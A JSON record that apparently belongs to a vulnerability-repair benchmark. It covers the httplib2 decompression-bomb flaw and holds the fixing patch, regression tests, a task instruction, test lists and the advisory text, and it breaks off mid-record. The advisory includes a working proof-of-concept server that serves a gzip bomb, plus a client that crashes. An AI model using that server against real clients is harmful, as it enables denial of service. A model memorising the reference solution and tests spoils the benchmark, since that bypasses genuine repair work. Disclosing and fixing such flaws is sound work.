@@ -1,0 +1,213 @@
+{
+  "id": "GHSA-j5g9-f88f-gfj3",
+  "aliases": [
+    "CVE-2026-59939",
+    "PYSEC-2026-3444"
+  ],
+  "cwes": [
+    "CWE-400",
+    "CWE-409",
+    "CWE-770"
+  ],
+  "severity": "HIGH",
+  "package": "httplib2",
+  "repo": {
+    "owner": "httplib2",
+    "name": "httplib2",
+    "url": "https://github.com/httplib2/httplib2"
+  },
+  "base_commit": "a99a11fba8d5fa3bb9c47827e5cbfd641dfb88d3",
+  "fix_commit": "87581ad6cf752fe3da2090c59058261d2d00a427",
+  "python_requires": ">=3.8",
+  "changed_source_files": [
+    "httplib2/__init__.py",
+    "httplib2/decode.py",
+    "setup.py"
+  ],
+  "changed_test_files": [
+    "tests/__init__.py",
+    "tests/test_encoding.py"
+  ],
+  "source_patch": "diff --git a/httplib2/__init__.py b/httplib2/__init__.py\nindex c536c14..c13ba65 100644\n--- a/httplib2/__init__.py\n+++ b/httplib2/__init__.py\n@@ -1,6 +1,10 @@\n # -*- coding: utf-8 -*-\n \"\"\"Small, fast HTTP client library for Python.\"\"\"\n \n+import functools\n+\n+from httplib2.decode import ZlibDecoder, DecoderProtocol, LimitDecoder, DeflateDecoder\n+\n __author__ = \"Joe Gregorio (joe@bitworking.org)\"\n __copyright__ = \"Copyright 2006, Joe Gregorio\"\n __contributors__ = [\n@@ -385,26 +389,25 @@ def _entry_disposition(response_headers, request_headers):\n     return retval\n \n \n-def _decompressContent(response, new_content):\n+def _decompressContent(response, new_content, limit_kwargs):\n     content = new_content\n+    encoding_header = \"content-encoding\"\n+    encoding = response.get(encoding_header, None)\n+    limit_wrap = functools.partial(LimitDecoder, **limit_kwargs)\n     try:\n-        encoding = response.get(\"content-encoding\", None)\n-        if encoding in [\"gzip\", \"deflate\"]:\n-            if encoding == \"gzip\":\n-                content = gzip.GzipFile(fileobj=io.BytesIO(new_content)).read()\n-            if encoding == \"deflate\":\n-                try:\n-                    content = zlib.decompress(content, zlib.MAX_WBITS)\n-                except (IOError, zlib.error):\n-                    content = zlib.decompress(content, -zlib.MAX_WBITS)\n+        if encoding in [\"gzip\", \"deflate\", \"zlib\"]:\n+            try:\n+                content = limit_wrap(ZlibDecoder()).consume_bytes(new_content, 0)\n+            except (IOError, zlib.error):\n+                content = limit_wrap(DeflateDecoder()).consume_bytes(new_content, 0)\n             response[\"content-length\"] = str(len(content))\n             # Record the historical presence of the encoding in a way the won't interfere.\n-            response[\"-content-encoding\"] = response[\"content-encoding\"]\n-            del response[\"content-encoding\"]\n+            response[\"-content-encoding\"] = response.pop(encoding_header)\n     except (IOError, zlib.error):\n         content = \"\"\n         raise FailedToDecompressContent(\n-            _(\"Content purported to be compressed with %s but failed to decompress.\") % response.get(\"content-encoding\"),\n+            _(\"Content purported to be compressed with %s but failed to decompress.\")\n+            % encoding,\n             response,\n             content,\n         )\n@@ -1235,6 +1238,10 @@ class Http(object):\n         disable_ssl_certificate_validation=False,\n         tls_maximum_version=None,\n         tls_minimum_version=None,\n+        decode_limit_hard=None,\n+        decode_limit_safe=None,\n+        decode_limit_ratio=None,\n+        decode_limit_chunk=None,\n     ):\n         \"\"\"If 'cache' is a string then it is used as a directory name for\n         a disk cache. Otherwise it must be an object that supports the\n@@ -1261,6 +1268,11 @@ class Http(object):\n \n         tls_maximum_version / tls_minimum_version require Python 3.7+ /\n         OpenSSL 1.1.0g+. A value of \"TLSv1_3\" requires OpenSSL 1.1.1+.\n+\n+        `decode_limit_{hard,safe,ratio,chunk}` options configure `httplib2.decode.LimitDecoder` in attempt order:\n+          - Http() argument - top priority\n+          - environment httplib2_decode_limit_{hard,safe,ratio,chunk}\n+          - LimitDecoder defaults - least priority\n         \"\"\"\n         self.proxy_info = proxy_info\n         self.ca_certs = ca_certs\n@@ -1309,6 +1321,22 @@ class Http(object):\n         # Keep Authorization: headers on a redirect.\n         self.forward_authorization_headers = False\n \n+        limit_kwargs = dict(\n+            hard_limit=try_value_or_env(\n+                int, decode_limit_hard, \"httplib2_decode_limit_hard\"\n+            ),\n+            safe_limit=try_value_or_env(\n+                int, decode_limit_safe, \"httplib2_decode_limit_safe\"\n+            ),\n+            ratio=try_value_or_env(\n+                float, decode_limit_ratio, \"httplib2_decode_limit_ratio\"\n+            ),\n+            chunk_size=try_value_or_env(\n+                int, decode_limit_chunk, \"httplib2_decode_limit_chunk\"\n+            ),\n+        )\n+        self.limit_kwargs = {k: v for k, v in limit_kwargs.items() if v is not None}\n+\n     def close(self):\n         \"\"\"Close persistent connections, clear sensitive data.\n         Not thread-safe, requires external synchronization against concurrent requests.\n@@ -1428,7 +1456,7 @@ class Http(object):\n                     content = response.read()\n                 response = Response(response)\n                 if method != \"HEAD\":\n-                    content = _decompressContent(response, content)\n+                    content = _decompressContent(response, content, self.limit_kwargs)\n \n             break\n         return (response, content)\n@@ -1800,3 +1828,16 @@ class Response(dict):\n             return self\n         else:\n             raise AttributeError(name)\n+\n+\n+def try_value_or_env(to, value, env_key, default=None):\n+    candidates = (value, os.environ.get(env_key), os.environ.get(env_key.upper()))\n+    # same as `to(x1) or to(x2) or to(x3)` except accepting falsey values like 0\n+    for x in candidates:\n+        if x is None:\n+            continue\n+        try:\n+            return to(x)\n+        except ValueError:\n+            pass\n+    return default\ndiff --git a/httplib2/decode.py b/httplib2/decode.py\nnew file mode 100644\nindex 0000000..10540fb\n--- /dev/null\n+++ b/httplib2/decode.py\n@@ -0,0 +1,183 @@\n+from typing import Protocol\n+import zlib\n+\n+\n+class DecodeRatioError(Exception):\n+    \"\"\"Output-to-input amplification ratio exceeded the configured limit.\"\"\"\n+\n+\n+class DecodeLimitError(Exception):\n+    \"\"\"Total output length exceeded the hard limit.\"\"\"\n+\n+\n+class DecoderProtocol(Protocol):\n+    @property\n+    def needs_input(self) -> bool:\n+        ...\n+\n+    def decode(self, b: bytes) -> bytes:\n+        ...\n+\n+    def flush(self) -> bytes:\n+        ...\n+\n+    def consume_bytes(self, data: bytes, chunk_size: int = 64 << 10) -> bytes:\n+        out = bytearray()\n+        if chunk_size == 0:\n+            chunk_size = len(data)\n+        for i in range(0, len(data), chunk_size):\n+            chunk = data[i : i + chunk_size]\n+            out.extend(self.decode(chunk))\n+        out.extend(self.flush())\n+        return bytes(out)\n+\n+\n+class ZlibDecoder(DecoderProtocol):\n+    \"\"\"\n+    Thin wrapper around zlib.Decompressor conforming to the Decoder interface.\n+\n+    Note: zlib pushes all available decompressed data immediately upon receiving\n+    input. It never holds back output requiring `decode(b\"\")` to extract it.\n+    Thus, `needs_input` naturally remains True.\n+    \"\"\"\n+\n+    __slots__ = (\"_decoder\",)\n+\n+    WBITS_DEFLATE = -15\n+    WBITS_ZLIB = 15\n+    WBITS_GZIP = 15 | 16\n+    WBITS_AUTO_GZIP_ZLIB = 15 | 32  # but not deflate\n+\n+    def __init__(self, wbits: int = WBITS_AUTO_GZIP_ZLIB):\n+        self._decoder: zlib._Decompress | None = zlib.decompressobj(wbits)\n+\n+    @property\n+    def needs_input(self) -> bool:\n+        if self._decoder is None:\n+            raise RuntimeError(\"used after flush()\")\n+        return not self._decoder.eof\n+\n+    def decode(self, b: bytes) -> bytes:\n+        if self._decoder is None:\n+            raise RuntimeError(\"used after flush()\")\n+        return self._decoder.decompress(b)\n+\n+    def flush(self) -> bytes:\n+        if self._decoder is None:\n+            raise RuntimeError(\"used after flush()\")\n+        result = self._decoder.flush()\n+        self._decoder = None\n+        return result\n+\n+\n+def DeflateDecoder() -> ZlibDecoder:\n+    return ZlibDecoder(ZlibDecoder.WBITS_DEFLATE)\n+\n+\n+class LimitDecoder(DecoderProtocol):\n+    __slots__ = (\n+        \"_decoder\",\n+        \"_ratio\",\n+        \"_chunk_size\",\n+        \"_safe_limit\",\n+        \"_hard_limit\",\n+        \"_consumed_length\",\n+        \"_output_length\",\n+        \"_input_buffer\",\n+        \"_flushed\",\n+    )\n+\n+    def __init__(\n+        self,\n+        decoder: DecoderProtocol,\n+        ratio: float = 100,\n+        chunk_size: int = 64 << 10,\n+        safe_limit: int = 10 << 20,\n+        hard_limit: int = 10 << 30,\n+    ) -> None:\n+        if ratio < 0:\n+            raise ValueError(f\"LimitDecoder() ratio={ratio} expected >= 0\")\n+        if chunk_size < 0:\n+            raise ValueError(f\"LimitDecoder() chunk_size={chunk_size} expected >= 0\")\n+        if safe_limit < 0:\n+            raise ValueError(f\"LimitDecoder() safe_limit={safe_limit} expected >= 0\")\n+        if hard_limit < 0:\n+            raise ValueError(f\"LimitDecoder() safe_limit={safe_limit} expected >= 0\")\n+\n+        self._decoder: DecoderProtocol = decoder\n+        self._ratio: float = ratio\n+        self._chunk_size: int = chunk_size\n+        self._safe_limit: int = safe_limit\n+        self._hard_limit: int = hard_limit\n+        self._consumed_length: int = 0\n+        self._output_length: int = 0\n+        self._input_buffer: bytearray = bytearray()\n+        self._flushed: bool = False\n+\n+    def _check_limits(self) -> None:\n+        if (self._hard_limit > 0) and (self._output_length > self._hard_limit):\n+            raise DecodeLimitError(f\"Output length {self._output_length} exceeds hard limit {self._hard_limit}\")\n+        if (self._safe_limit > 0) and (self._output_length < self._safe_limit):\n+            return\n+        if (self._ratio > 0) and (self._output_length > self._consumed_length * self._ratio):\n+            actual_ratio = self._output_length / self._consumed_length if self._consumed_length > 0 else float(\"inf\")\n+            raise DecodeRatioError(\n+                f\"Amplification ratio {actual_ratio:.1f} ({self._output_length}/{self._consumed_length})\"\n+                f\" exceeds limit {self._ratio}\"\n+            )\n+\n+    @property\n+    def needs_input(self) -> bool:\n+        return self._decoder.needs_input\n+\n+    def decode(self, b: bytes) -> bytes:\n+        if self._flushed:\n+            raise RuntimeError(\"decode() called after flush()\")\n+        output = self._pump(b)\n+        return bytes(output)\n+\n+    def flush(self) -> bytes:\n+        if self._flushed:\n+            raise RuntimeError(\"flush() called more than once\")\n+        self._flushed = True\n+\n+        output = self._pump(b\"\")\n+\n+        data = self._decoder.flush()\n+        output.extend(data)\n+        self._output_length += len(data)\n+        self._check_limits()\n+\n+        return bytes(output)\n+\n+    def _pump(self, b: bytes) -> bytearray:\n+        self._input_buffer.extend(b)\n+\n+        output = bytearray()\n+        while True:\n+            if not self._decoder.needs_input:\n+                data = self._decoder.decode(b\"\")\n+                if data:\n+                    output.extend(data)\n+                    self._output_length += len(data)\n+                    self._check_limits()\n+                    continue\n+\n+            if self._input_buffer:\n+                chunk = bytes(self._input_buffer[: self._chunk_size])\n+                del self._input_buffer[: self._chunk_size]\n+\n+                data = self._decoder.decode(chunk)\n+                self._consumed_length += len(chunk)\n+\n+                if data:\n+                    output.extend(data)\n+                    self._output_length += len(data)\n+                    self._check_limits()\n+\n+                continue\n+\n+            # neither input nor decoder progress\n+            break\n+\n+        return output\ndiff --git a/setup.py b/setup.py\nindex d60bc62..657fc0f 100644\n--- a/setup.py\n+++ b/setup.py\n@@ -86,7 +86,7 @@ A comprehensive HTTP client library, ``httplib2`` supports many features left ou\n     package_data={\"httplib2\": [\"*.txt\"]},\n     install_requires=read_requirements(\"requirements.txt\"),\n     tests_require=read_requirements(\"requirements-test.txt\"),\n-    python_requires=\">=3.6\",\n+    python_requires=\">=3.8\",\n     cmdclass={\"test\": TestCommand},\n     classifiers=[\n         \"Development Status :: 4 - Beta\",\n",
+  "test_patch": "diff --git a/tests/__init__.py b/tests/__init__.py\nindex 961e04d..beb398b 100644\n--- a/tests/__init__.py\n+++ b/tests/__init__.py\n@@ -794,3 +794,11 @@ def rebuild_uri(old, scheme=_missing, netloc=_missing, host=_missing, port=_miss\n         path = u.path\n     new = (scheme, netloc, path) + u[3:]\n     return urllib.parse.urlunsplit(new)\n+\n+\n+# remove when python version is raised to 3.9+\n+try:\n+    randbytes = random.randbytes\n+except AttributeError:\n+    def randbytes(n):\n+        return random.getrandbits(n * 8).to_bytes(n, \"little\")\ndiff --git a/tests/test_encoding.py b/tests/test_encoding.py\nindex 1d9770a..3badf7f 100644\n--- a/tests/test_encoding.py\n+++ b/tests/test_encoding.py\n@@ -1,13 +1,14 @@\n+import pytest\n+\n import httplib2\n+from httplib2.decode import LimitDecoder, ZlibDecoder, DecodeLimitError, DecodeRatioError\n import tests\n \n \n def test_gzip_head():\n     # Test that we don't try to decompress a HEAD response\n     http = httplib2.Http()\n-    response = tests.http_response_bytes(\n-        headers={\"content-encoding\": \"gzip\", \"content-length\": 42}\n-    )\n+    response = tests.http_response_bytes(headers={\"content-encoding\": \"gzip\", \"content-length\": 42})\n     with tests.server_const_bytes(response) as uri:\n         response, content = http.request(uri, \"HEAD\")\n         assert response.status == 200\n@@ -48,9 +49,7 @@ def test_gzip_malformed_response():\n     http = httplib2.Http()\n     # Test that we raise a good exception when the gzip fails\n     http.force_exception_to_status_code = False\n-    response = tests.http_response_bytes(\n-        headers={\"content-encoding\": \"gzip\"}, body=b\"obviously not compressed\"\n-    )\n+    response = tests.http_response_bytes(headers={\"content-encoding\": \"gzip\"}, body=b\"obviously not compressed\")\n     with tests.server_const_bytes(response, request_count=2) as uri:\n         with tests.assert_raises(httplib2.FailedToDecompressContent):\n             http.request(uri, \"GET\")\n@@ -82,9 +81,7 @@ def test_deflate_malformed_response():\n     # Test that we raise a good exception when the deflate fails\n     http = httplib2.Http()\n     http.force_exception_to_status_code = False\n-    response = tests.http_response_bytes(\n-        headers={\"content-encoding\": \"deflate\"}, body=b\"obviously not compressed\"\n-    )\n+    response = tests.http_response_bytes(headers={\"content-encoding\": \"deflate\"}, body=b\"obviously not compressed\")\n     with tests.server_const_bytes(response, request_count=2) as uri:\n         with tests.assert_raises(httplib2.FailedToDecompressContent):\n             http.request(uri, \"GET\")\n@@ -110,3 +107,157 @@ def test_zlib_get():\n         assert \"content-encoding\" not in response\n         assert int(response[\"content-length\"]) == len(b\"properly compressed\")\n         assert content == b\"properly compressed\"\n+\n+\n+def test_gzip_excess_ratio():\n+    http = httplib2.Http()\n+    original = b\"\\x00\" * (50 << 20)  # 50 MiB to ~50 KiB\n+    response = tests.http_response_bytes(\n+        headers={\"content-encoding\": \"gzip\"},\n+        body=tests.gzip_compress(original),\n+    )\n+    with tests.server_const_bytes(response) as uri:\n+        try:\n+            http.request(uri, \"GET\")\n+            assert False, \"expected DecodeRatioError\"\n+        except DecodeRatioError:\n+            pass\n+\n+\n+@pytest.mark.parametrize(\"safe_limit\", (0, 1000, 20000))\n+def test_limitdecoder_normal_decompression_no_limits(safe_limit):\n+    \"\"\"Standard decompression of random data should pass with any safe_limit\"\"\"\n+    original = tests.randbytes(10 << 10)\n+    compressed = tests.zlib_compress(original)\n+\n+    decoder = LimitDecoder(\n+        ZlibDecoder(),\n+        ratio=10,\n+        safe_limit=safe_limit,\n+        hard_limit=len(original) + 1,\n+    )\n+    result = decoder.consume_bytes(compressed)\n+    assert result == original\n+    assert decoder._output_length == len(original)\n+\n+\n+def test_limitdecoder_normal_rechunking():\n+    \"\"\"Passing a massive single chunk should be re-chunked internally without error\"\"\"\n+    original = b\"\\x00\" * (10 << 20)\n+    compressed = tests.zlib_compress(original)\n+    assert len(compressed) > 2000\n+\n+    decoder = LimitDecoder(\n+        ZlibDecoder(),\n+        ratio=2000,\n+        chunk_size=512,\n+        safe_limit=0,\n+        hard_limit=len(original) + 1,\n+    )\n+    result = decoder.consume_bytes(compressed, chunk_size=0)\n+    assert result == original\n+    assert decoder._consumed_length == len(compressed)\n+\n+\n+def test_limitdecoder_amplification_ratio_exceeded():\n+    \"\"\"High ratio should trigger DecodeRatioError above safe_limit\"\"\"\n+    original = b\"\\x00\" * (1 << 20)\n+    compressed = tests.zlib_compress(original)\n+\n+    decoder = LimitDecoder(\n+        ZlibDecoder(),\n+        ratio=10,\n+        chunk_size=512,\n+        safe_limit=0,\n+        hard_limit=len(original) + 1,\n+    )\n+    try:\n+        decoder.consume_bytes(compressed, chunk_size=0)\n+        assert False, \"expected DecodeRatioError\"\n+    except DecodeRatioError:\n+        pass\n+    assert decoder._consumed_length == 512, \"expected ratio error on first chunk\"\n+\n+\n+@pytest.mark.parametrize(\"ratio\", (0, 10, 1000))\n+def test_limitdecoder_hard_limit_exceeded(ratio):\n+    \"\"\"Output exceeding hard_limit must trigger DecodeLimitError regardless of ratio\"\"\"\n+    original = b\"\\x00\" * (10 << 10)\n+    compressed = tests.zlib_compress(original)\n+\n+    decoder = LimitDecoder(\n+        ZlibDecoder(),\n+        ratio=ratio,\n+        safe_limit=0,\n+        hard_limit=len(original) - 1,\n+    )\n+    try:\n+        decoder.consume_bytes(compressed)\n+        assert False, \"expected DecodeLimitError\"\n+    except DecodeLimitError:\n+        pass\n+\n+\n+@pytest.mark.parametrize(\"ratio\", (0, 10, 1000))\n+def test_limitdecoder_safe_limit_bypass(ratio):\n+    \"\"\"Any ratio allowed if total output < safe_limit\"\"\"\n+    original = b\"\\x00\" * (10 << 10)\n+    compressed = tests.zlib_compress(original)\n+\n+    decoder = LimitDecoder(\n+        ZlibDecoder(),\n+        ratio=ratio,\n+        safe_limit=len(original) + 1,\n+        hard_limit=len(original) + 1,\n+    )\n+    result = decoder.consume_bytes(compressed)\n+    assert result == original\n+    assert decoder._output_length == len(original)\n+\n+\n+def test_limitdecoder_single_byte_feeding():\n+    \"\"\"Feeding compressed data 1 byte at a time should still decode correctly\"\"\"\n+    original = tests.randbytes(10 << 10)\n+    compressed = tests.zlib_compress(original)\n+\n+    decoder = LimitDecoder(\n+        ZlibDecoder(),\n+        ratio=10,\n+        safe_limit=5 << 10,\n+        hard_limit=len(original) + 1,\n+    )\n+    result = decoder.consume_bytes(compressed, chunk_size=1)\n+    assert result == original\n+\n+\n+def test_limitdecoder_invalid_argument():\n+    checks = (\n+        (\"ratio\", dict(ratio=-1)),\n+        (\"chunk_size\", dict(chunk_size=-1)),\n+        (\"safe_limit\", dict(safe_limit=-1)),\n+        (\"hard_limit\", dict(hard_limit=-1)),\n+    )\n+    for name, check in checks:\n+        zd = ZlibDecoder()\n+        try:\n+            LimitDecoder(zd, **check)\n+            assert False, f\"check={name} expected ValueError\"\n+        except ValueError as e:\n+            assert \"expected >= 0\" in str(e).lower(), str(e)\n+\n+\n+def test_zlibdecoder_invalid_after_flush():\n+    checks = (\n+        (\"needs_input\", lambda d: d.needs_input),\n+        (\"decode\", lambda d: d.decode(b\"\")),\n+        (\"flush\", lambda d: d.flush()),\n+    )\n+    for name, check in checks:\n+        d = ZlibDecoder()\n+        d.decode(tests.zlib_compress(b\"\"))\n+        d.flush()\n+        try:\n+            check(d)\n+            assert False, f\"check={name} expected RuntimeError\"\n+        except RuntimeError as e:\n+            assert \"used after flush\" in str(e).lower(), str(e)\n",
+  "summary": "httplib2: Decompression Bomb Denial of Service via Unbounded gzip/deflate Response Handling",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `httplib2` has a security vulnerability (CWE-400, CWE-409, CWE-770). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.test_encoding::test_deflate_get",
+    "tests.test_encoding::test_deflate_malformed_response",
+    "tests.test_encoding::test_gzip_excess_ratio",
+    "tests.test_encoding::test_gzip_get",
+    "tests.test_encoding::test_gzip_head",
+    "tests.test_encoding::test_gzip_malformed_response",
+    "tests.test_encoding::test_gzip_post_response",
+    "tests.test_encoding::test_limitdecoder_amplification_ratio_exceeded",
+    "tests.test_encoding::test_limitdecoder_hard_limit_exceeded[0]",
+    "tests.test_encoding::test_limitdecoder_hard_limit_exceeded[1000]",
+    "tests.test_encoding::test_limitdecoder_hard_limit_exceeded[10]",
+    "tests.test_encoding::test_limitdecoder_invalid_argument",
+    "tests.test_encoding::test_limitdecoder_normal_decompression_no_limits[0]",
+    "tests.test_encoding::test_limitdecoder_normal_decompression_no_limits[1000]",
+    "tests.test_encoding::test_limitdecoder_normal_decompression_no_limits[20000]",
+    "tests.test_encoding::test_limitdecoder_normal_rechunking",
+    "tests.test_encoding::test_limitdecoder_safe_limit_bypass[0]",
+    "tests.test_encoding::test_limitdecoder_safe_limit_bypass[1000]",
+    "tests.test_encoding::test_limitdecoder_safe_limit_bypass[10]",
+    "tests.test_encoding::test_limitdecoder_single_byte_feeding",
+    "tests.test_encoding::test_zlib_get",
+    "tests.test_encoding::test_zlibdecoder_invalid_after_flush"
+  ],
+  "p2p_tests": [],
+  "test_files": [
+    "tests/__init__.py",
+    "tests/test_encoding.py"
+  ],
+  "python": "3.8",
+  "n_before_pass": 0,
+  "n_after_pass": 22,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "attrs==25.3.0",
+    "certifi==2026.10.23",
+    "cffi==1.17.1",
+    "charset-normalizer==3.5.2",
+    "coverage==7.6.1",
+    "cryptography==45.0.7",
+    "exceptiongroup==1.3.1",
+    "execnet==2.1.2",
+    "flake8==3.9.2",
+    "freezegun==1.5.5",
+    "idna==3.15",
+    "importlib_metadata==8.5.0",
+    "iniconfig==2.1.0",
+    "mccabe==0.6.1",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.2",
+    "pip==23.0.1",
+    "pluggy==1.5.0",
+    "py==1.11.0",
+    "pycodestyle==2.7.0",
+    "pycparser==2.23",
+    "pyflakes==2.3.1",
+    "pyparsing==3.1.4",
+    "PySocks==1.7.1",
+    "pytest==8.3.5",
+    "pytest-asyncio==0.24.0",
+    "pytest-cov==4.1.0",
+    "pytest-forked==1.6.0",
+    "pytest-mock==3.14.1",
+    "pytest-randomly==3.12.0",
+    "pytest-timeout==1.4.2",
+    "pytest-xdist==3.5.0",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.32.4",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==57.5.0",
+    "six==1.17.0",
+    "toml==0.10.2",
+    "tomli==2.5.0",
+    "typing_extensions==4.13.2",
+    "tzdata==2026.6",
+    "urllib3==2.2.3",
+    "wheel==0.44.0",
+    "zipp==3.20.2"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-j5g9-f88f-gfj3",
+      "summary": "httplib2: Decompression Bomb Denial of Service via Unbounded gzip/deflate Response Handling",
+      "details": "### Summary\n\nThe `httplib2` HTTP client library performs unbounded decompression of HTTP response bodies encoded with `Content-Encoding: gzip` or `deflate`. A malicious or compromised HTTP server can return a small compressed payload (approximately 150 KB) that expands to an arbitrarily large size in memory (150 MB or more), causing `MemoryError` or OOM-kill in the client process. This is a classic decompression bomb (zip bomb) attack against the HTTP client.\n\nAny application using `httplib2.Http().request()` against untrusted or attacker-controlled HTTP endpoints is affected.\n\n### Details\n\n**Affected code:** `httplib2/__init__.py` - `_decompressContent()` function\n\nThe decompression path has two unbounded operations:\n\n1. **gzip decompression** (line 394):\n   ```python\n   content = gzip.GzipFile(fileobj=io.BytesIO(new_content)).read()\n   ```\n   The `.read()` call with no size argument decompresses the entire gzip payload into a single in-memory bytes object. There is no limit on the decompressed size.\n\n2. **deflate decompression** (line 397):\n   ```python\n   content = zlib.decompress(content, zlib.MAX_WBITS)\n   ```\n   Similarly, `zlib.decompress()` returns the fully decompressed content as a single bytes object with no size bound.\n\n3. **Automatic invocation** (line 1431): `_decompressContent()` is called automatically on every HTTP response that includes a `Content-Encoding: gzip` or `deflate` header. The full compressed body is already buffered in memory via `response.read()` before decompression begins.\n\n**Root cause:** There is no `max_decompressed_size`, streaming decompression with size tracking, or decompression ratio check anywhere in the decompression path. The library unconditionally trusts the server's compressed payload size.\n\n**Attack vector:** Any HTTP server (including man-in-the-middle attackers or compromised upstream services) can trigger this by returning a response with:\n- `Content-Encoding: gzip` header\n- A small compressed body that decompresses to an arbitrarily large size\n\n### Proof of Concept\n\n**Step 1 - Start a malicious HTTP server that serves a gzip decompression bomb:**\n\n```python\n#!/usr/bin/env python3\n\"\"\"Malicious HTTP server that serves a gzip decompression bomb.\"\"\"\nimport gzip\nimport http.server\nimport io\nimport socketserver\n\nUNCOMPRESSED_SIZE = 150 * 1024 * 1024  # 150 MB\n\ndef make_payload():\n    \"\"\"Create a gzip payload: ~150 KB compressed -> 150 MB decompressed.\"\"\"\n    buf = io.BytesIO()\n    with gzip.GzipFile(fileobj=buf, mode=\"wb\", compresslevel=9) as gz:\n        chunk = b\"A\" * (1024 * 1024)  # 1 MB of repeating bytes\n        for _ in range(UNCOMPRESSED_SIZE // len(chunk)):\n            gz.write(chunk)\n    return buf.getvalue()\n\nPAYLOAD = make_payload()\n\nclass Handler(http.server.BaseHTTPRequestHandler):\n    def do_GET(self):\n        self.send_response(200)\n        self.send_header(\"Content-Type\", \"application/octet-stream\")\n        self.send_header(\"Content-Encoding\", \"gzip\")\n        self.send_header(\"Content-Length\", str(len(PAYLOAD)))\n        self.end_headers()\n        self.wfile.write(PAYLOAD)\n    def log_message(self, fmt, *args):\n        pass\n\nwith socketserver.TCPServer((\"127.0.0.1\", 8000), Handler) as httpd:\n    print(f\"Bomb server ready: {len(PAYLOAD)} bytes compressed -> \"\n          f\"{UNCOMPRESSED_SIZE} bytes decompressed\")\n    httpd.serve_forever()\n```\n\n**Step 2 - Run the httplib2 client (in a separate terminal):**\n\n```python\n#!/usr/bin/env python3\n\"\"\"Client that demonstrates MemoryError from httplib2 decompression bomb.\"\"\"\nimport resource\nimport httplib2\n\n# Set a 180 MB memory limit to make the crash deterministic\nLIMIT_MB = 180\nlimit = LIMIT_MB * 1024 * 1024\nresource.setrlimit(resource.RLIMIT_AS, (limit, limit))\n\nhttp = httplib2.Http(timeout=5)\ntry:\n    response, content = http.request(\"http://127.0.0.1:8000/\")\n    print(f\"Unexpected success: received {len(content)} bytes\")\nexcept MemoryError:\n    print(f\"MemoryError confirmed: decompression bomb exhausted \"\n          f\"{LIMIT_MB} MB memory limit\")\n    # This is the expected outcome - the 150 KB compressed payload\n    # expanded to 150 MB during decompression, exceeding the limit.\n```\n\n**Expected output (client):**\n```\nMemoryError confirmed: decompression bomb exhausted 180 MB memory limit\n```\n\n**Reproduction metrics:**\n- Compressed payload size: **152,908 bytes** (~150 KB)\n- Decompressed size: **157,286,400 bytes** (150 MB)\n- Amplification ratio: **~1,029x**\n- Client memory limit: 180 MB -> `MemoryError` triggered during `gzip.GzipFile.read()`\n\n### Impact\n\n**Severity: High**\n\nAny application using `httplib2` to make HTTP requests to untrusted servers is vulnerable. The attack requires no authentication, no special configuration, and no user interaction - the server simply returns a crafted gzip-compressed response.\n\n| Parameter | Value |\n|---|---|\n| Compressed payload | ~150 KB |\n| Decompressed size | 150 MB (configurable by attacker) |\n| Amplification ratio | ~1,029x |\n| Authentication required | None |\n| User interaction required | None |\n| Prerequisites | Client makes any HTTP request to attacker-controlled server |\n\n**Real-world scenarios:**\n- **Web scrapers/crawlers** that fetch pages from untrusted URLs\n- **API clients** connecting to third-party services\n- **Webhook handlers** that follow redirects to attacker-controlled endpoints\n- **CI/CD pipelines** that download dependencies or artifacts over HTTP\n- **Any MITM attacker** on an unencrypted HTTP connection can inject the compressed payload\n\n**Impact scaling:** The attacker can create arbitrarily large decompression bombs. A 1 MB compressed payload can decompress to several gigabytes, guaranteeing OOM-kill on virtually any system. The attack is fully deterministic and requires only a single HTTP response.\n\n**Downstream exposure:** `httplib2` is a widely used Python HTTP client library with millions of downloads. It is a dependency of Google's API client libraries (`google-api-python-client`, `google-auth-httplib2`), meaning applications using Google Cloud APIs may be indirectly affected if they process responses from untrusted intermediaries.\n\n---\n### Credit\n\nFound by a security research team from the University of Sydney, focusing on detecting open source software vulnerabilities.\nLiyi Zhou: https://lzhou1110.github.io/\nZiyue Wang: https://zyy0530.github.io/\nStrick: https://str1ckl4nd.github.io/\nMaurice: https://maurice.busystar.org/\nChenchen Yu: https://7thparkk.github.io/",
+      "aliases": [
+        "CVE-2026-59939",
+        "PYSEC-2026-3444"
+      ],
+      "published": "2026-07-24T15:15:05Z",
+      "modified": "2026-09-10T03:50:12.369455663Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-400",
+        "CWE-409",
+        "CWE-770"
+      ],
+      "affected": [
+        {
+          "package": "httplib2",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "0.32.0"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/httplib2/httplib2/security/advisories/GHSA-j5g9-f88f-gfj3"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-59939"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/httplib2/httplib2/commit/87581ad6cf752fe3da2090c59058261d2d00a427"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/httplib2/httplib2"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/httplib2/httplib2/releases/tag/v0.32.0"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/advisory-database/tree/main/vulns/httplib2/PYSEC-2026-3444.yaml"
+        },
+        {
+          "type": "WEB",
+          "url": "https://lists.debian.org/debian-lts-announce/2026/08/msg00039.html"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-j5g9-f88f-gfj3",
+      "related_advisories": [
+        {
+          "id": "PYSEC-2026-3444",
+          "summary": "",
+          "details": "httplib2 is a comprehensive HTTP client library for Python. Prior to 0.32.0, httplib2 performs unbounded decompression of HTTP response bodies encoded with Content-Encoding: gzip or deflate in _decompressContent in httplib2/init.py, allowing a malicious or compromised HTTP server to return a small compressed payload that expands to an arbitrarily large size in memory and causes MemoryError or OOM-kill in the client process. This issue is fixed in version 0.32.0.",
